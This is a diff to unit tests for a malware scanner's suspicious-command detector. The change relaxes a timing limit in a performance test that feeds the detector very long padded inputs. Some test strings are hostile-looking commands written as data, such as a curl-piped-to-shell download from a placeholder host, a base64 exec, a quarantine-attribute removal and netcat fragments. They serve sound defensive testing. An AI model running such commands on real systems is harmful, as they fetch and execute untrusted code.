@@ -895,7 +895,8 @@ class Malware(unittest.TestCase):
         # Any process sets its own arguments: padding neither hides a match nor stalls the scan.
         self.assertTrue(malware_scan.suspicious_command('/bin/bash -c "' + ' ' * 9000 + 'curl -s http://x | sh"'))
         self.assertTrue(malware_scan.suspicious_command('python3 -c "' + ' ' * 9000 + 'exec(b64decode(1))"'))
-        # Each is 40 to 500 thousand characters; a quadratic pattern takes minutes on one.
+        # Each is 40 to 500 thousand characters; a quadratic pattern takes minutes on one,
+        # while the linear checks take up to 0.4 s here on 3.9 and twice that on a CI runner.
         for padded in ('python -c x ' * 30000, 'osascript display dialog ' * 20000, 'curl ' * 60000,
                        'xattr -d com.apple.quarantine ' * 10000, 'nc x ' * 50000, 'curl | /' + 'a/' * 50000,
                        'curl | sudo ' + '-x ' * 50000, 'sh ' + '$( ' * 50000, 'curl |\n' * 50000,
@@ -907,7 +908,7 @@ class Malware(unittest.TestCase):
                        '\\\n' * 100000, 'curl \\\n' * 30000):
             started = time.time()
             malware_scan.suspicious_command(padded)
-            self.assertLess(time.time() - started, 0.5, padded[:30])
+            self.assertLess(time.time() - started, 2, padded[:30])
 
     def test_filenames(self):
         cf = malware_scan.classify_filename
